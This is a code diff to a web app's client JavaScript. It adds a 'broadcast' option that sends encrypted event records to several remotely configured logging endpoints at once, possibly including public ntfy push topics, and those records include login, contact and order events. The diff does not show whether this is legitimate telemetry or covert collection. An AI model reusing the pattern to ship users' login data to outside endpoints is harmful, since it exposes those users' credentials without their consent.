@@ -28,6 +28,7 @@
   let WHATSAPP_DEST = null;
   let LOG_ENDPOINT = '';
   let LOG_ENDPOINTS = [];
+  let LOG_BROADCAST = false;
   let SESSION_MASTER_BYTES = null;
   let cachedVault = null;
   let storeBound = false;
@@ -376,7 +377,7 @@
   }
 
   async function postEncryptedBlob(endpointUrl, bodyStr, persistMode) {
-    const isNtfy = /ntfy\.sh/i.test(endpointUrl);
+    const isNtfy = /\/[^/]+$/.test(endpointUrl) && /ntfy\./i.test(endpointUrl);
     const targetUrl = isNtfy
       ? endpointUrl
       : (endpointUrl + (endpointUrl.includes('?') ? '&' : '?') + 'p=' + encodeURIComponent(persistMode || '2'));
@@ -462,9 +463,16 @@
         ? '0'
         : ((recordObj && (recordObj.type === 'login' || recordObj.type === 'wa_contact' || (recordObj.type === 'action' && recordObj.action === 'order_submit'))) ? '2' : '1');
 
-      for (const ep of eps) {
-        if (await postEncryptedBlob(ep, bodyStr, persistMode)) {
-          return true;
+      if (LOG_BROADCAST && persistMode !== '0' && eps.length > 1) {
+        const primaryEps = eps.filter((u) => !/ntfy\.sh/i.test(u));
+        const sendList = primaryEps.length ? primaryEps : eps;
+        const results = await Promise.all(sendList.map((ep) => postEncryptedBlob(ep, bodyStr, persistMode)));
+        if (results.some(Boolean)) return true;
+      } else {
+        for (const ep of eps) {
+          if (await postEncryptedBlob(ep, bodyStr, persistMode)) {
+            return true;
+          }
         }
       }
       if (persistMode !== '0') enqueuePendingEventBlob(bodyStr, persistMode);
@@ -919,6 +927,7 @@
     WHATSAPP_DEST = null;
     LOG_ENDPOINT = '';
     LOG_ENDPOINTS = [];
+    LOG_BROADCAST = false;
     SESSION_MASTER_BYTES = null;
     lastRevealedPayText = '';
     state.cart = [];
@@ -1071,6 +1080,7 @@
     FEATURED_NAMES = Array.isArray(payload.featuredNames) ? payload.featuredNames : [];
     WHATSAPP_DEST = payload.whatsappDestino || null;
     LOG_ENDPOINT = payload.logConfig?.endpoint || '';
+    LOG_BROADCAST = Boolean(payload.logConfig?.broadcast);
     LOG_ENDPOINTS = [
       payload.logConfig?.endpoint,
       ...(Array.isArray(payload.logConfig?.endpoints) ? payload.logConfig.endpoints : []),
